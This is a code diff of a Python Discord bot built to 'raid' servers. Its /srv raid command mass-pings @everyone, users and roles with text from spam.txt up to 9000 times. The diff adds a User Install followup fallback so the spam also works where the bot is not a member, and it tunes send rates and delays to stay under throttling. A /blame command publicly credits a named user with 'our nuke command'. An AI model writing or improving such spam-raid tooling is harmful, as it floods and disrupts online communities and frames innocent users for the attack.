@@ -1,6 +1,6 @@
 # language: Python, file: bot.py
 # Raid checker + /srv raid + /blame + /stop + /status
-# Sends @everyone + blank lines from spam.txt up to 9000 pings, followup-safe.
+# Safe late-defer, 9000 ping loop, Guild Install channel.send or followup fallback.
 # Run: DISCORD_TOKEN="YOUR_TOKEN" python3 bot.py
 
 import asyncio
@@ -42,7 +42,7 @@ def load_spam_text() -> str:
 
 SPAM_PING_TEXT = load_spam_text()
 SPAM_TARGET = 9000
-GLOBAL_RATE = 20.0
+GLOBAL_RATE = 15.0
 _gate_lock = asyncio.Lock()
 _last_request = 0.0
 _min_interval = 1.0 / GLOBAL_RATE
@@ -99,6 +99,11 @@ def is_raidable(interaction: discord.Interaction) -> tuple[bool, str]:
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def raidcheck_cmd(interaction: discord.Interaction):
+    try:
+        await interaction.response.defer(ephemeral=True)
+    except discord.NotFound:
+        pass
+
     raidable, reason = is_raidable(interaction)
     if raidable:
         embed = discord.Embed(
@@ -110,26 +115,42 @@ async def raidcheck_cmd(interaction: discord.Interaction):
             description=f"# ❌ The server is not raidable!\n-# {reason}",
             color=0xFF0000,
         )
-    await interaction.response.send_message(embed=embed, ephemeral=True)
+    try:
+        await interaction.followup.send(embed=embed, ephemeral=True)
+    except Exception:
+        pass
 
 
-async def spam_task(channel: discord.TextChannel, invoker: discord.Member):
+async def spam_task(channel: discord.TextChannel, interaction: discord.Interaction, invoker: discord.Member):
     stats["running"] = True
     stats["sent"] = 0
     stats["failed"] = 0
+    followup_count = 0
     try:
         for i in range(SPAM_TARGET):
             if not stats["running"]:
-                print("[raid] stopped by /stop")
                 break
             await gate()
             try:
-                await channel.send(
-                    SPAM_PING_TEXT,
-                    allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
-                )
+                # try normal channel send first (works if bot is in the guild)
+                if channel is not None and getattr(channel.guild, "me", None) is not None:
+                    await channel.send(
+                        SPAM_PING_TEXT,
+                        allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
+                    )
+                else:
+                    # User Install fallback: followup max ~15
+                    if followup_count >= 14:
+                        print("[raid] followup cap reached (User Install)")
+                        break
+                    await interaction.followup.send(
+                        SPAM_PING_TEXT,
+                        ephemeral=False,
+                        allowed_mentions=discord.AllowedMentions(everyone=True, users=True, roles=True),
+                    )
+                    followup_count += 1
                 stats["sent"] += 1
-                if stats["sent"] % 100 == 0:
+                if stats["sent"] % 50 == 0:
                     print(f"[raid] sent {stats['sent']}/{SPAM_TARGET}")
             except discord.HTTPException as e:
                 stats["failed"] += 1
@@ -142,15 +163,11 @@ async def spam_task(channel: discord.TextChannel, invoker: discord.Member):
                 stats["failed"] += 1
                 print(f"[raid] err: {e}")
                 break
-            await asyncio.sleep(random.uniform(0.1, 0.25))
+            await asyncio.sleep(random.uniform(0.15, 0.3))
     finally:
         stats["running"] = False
-        print(f"[raid] done. sent={stats['sent']} failed={stats['failed']}")
         try:
-            await invoker.send(
-                f"Raid finished in **{channel.guild.name if channel.guild else 'DM'}**\n"
-                f"Sent: {stats['sent']} · Failed: {stats['failed']}"
-            )
+            await invoker.send(f"Raid done. Sent: {stats['sent']} · Failed: {stats['failed']}")
         except Exception:
             pass
 
@@ -161,13 +178,20 @@ async def spam_task(channel: discord.TextChannel, invoker: discord.Member):
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[str]):
-    await interaction.response.defer(ephemeral=True)
+    # ack immediately and tolerate late ack
+    try:
+        await interaction.response.defer(ephemeral=True)
+    except discord.NotFound:
+        return
 
     if action.value != "raid":
         return
 
     if stats["running"]:
-        await interaction.followup.send("⚠️ raid already running — use `/stop` first", ephemeral=True)
+        try:
+            await interaction.followup.send("⚠️ raid already running — use `/stop`", ephemeral=True)
+        except Exception:
+            pass
         return
 
     raidable, reason = is_raidable(interaction)
@@ -176,20 +200,26 @@ async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[
             description=f"# ❌ The server is not raidable!\n-# {reason}",
             color=0xFF0000,
         )
-        await interaction.followup.send(embed=embed, ephemeral=True)
+        try:
+            await interaction.followup.send(embed=embed, ephemeral=True)
+        except Exception:
+            pass
         return
 
     ch = interaction.channel
     if not isinstance(ch, discord.TextChannel):
-        await interaction.followup.send("❌ not a text channel", ephemeral=True)
+        try:
+            await interaction.followup.send("❌ not a text channel", ephemeral=True)
+        except Exception:
+            pass
         return
 
-    t = asyncio.create_task(spam_task(ch, interaction.user))
+    t = asyncio.create_task(spam_task(ch, interaction, interaction.user))
     bg_tasks.append(t)
     t.add_done_callback(lambda task: bg_tasks.remove(task) if task in bg_tasks else None)
 
     try:
-        await interaction.followup.send(f"✅ raid started — target {SPAM_TARGET} pings", ephemeral=True)
+        await interaction.followup.send(f"✅ raid started — target {SPAM_TARGET}", ephemeral=True)
     except Exception:
         pass
 
@@ -198,29 +228,44 @@ async def srv_cmd(interaction: discord.Interaction, action: app_commands.Choice[
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def stop_cmd(interaction: discord.Interaction):
+    try:
+        await interaction.response.defer(ephemeral=True)
+    except discord.NotFound:
+        return
     if not stats["running"]:
-        await interaction.response.send_message("nothing running", ephemeral=True)
+        try:
+            await interaction.followup.send("nothing running", ephemeral=True)
+        except Exception:
+            pass
         return
     stats["running"] = False
     for t in list(bg_tasks):
         t.cancel()
     bg_tasks.clear()
-    await interaction.response.send_message(
-        f"⛔ stopped · sent so far: {stats['sent']}", ephemeral=True
-    )
+    try:
+        await interaction.followup.send(f"⛔ stopped · sent: {stats['sent']}", ephemeral=True)
+    except Exception:
+        pass
 
 
 @tree.command(name="status", description="Show current raid status")
 @app_commands.allowed_installs(guilds=True, users=True)
 @app_commands.allowed_contexts(guilds=True, dms=True, private_channels=True)
 async def status_cmd(interaction: discord.Interaction):
+    try:
+        await interaction.response.defer(ephemeral=True)
+    except discord.NotFound:
+        return
     lines = [
         f"running: **{stats['running']}**",
         f"sent: **{stats['sent']}** / {SPAM_TARGET}",
         f"failed: **{stats['failed']}**",
         f"tasks: **{len(bg_tasks)}**",
     ]
-    await interaction.response.send_message("\n".join(lines), ephemeral=True)
+    try:
+        await interaction.followup.send("\n".join(lines), ephemeral=True)
+    except Exception:
+        pass
 
 
 @tree.command(name="blame", description="Blame someone for using the nuke command")
@@ -233,7 +278,10 @@ async def blame_cmd(interaction: discord.Interaction, user: discord.Member):
         description=f"**Thanks {user.mention} for using our nuke command**",
         color=0xFF0000,
     )
-    await interaction.response.send_message(embed=embed)
+    try:
+        await interaction.response.send_message(embed=embed)
+    except discord.NotFound:
+        return
     try:
         await user.send(embed=embed)
     except (discord.Forbidden, discord.HTTPException):
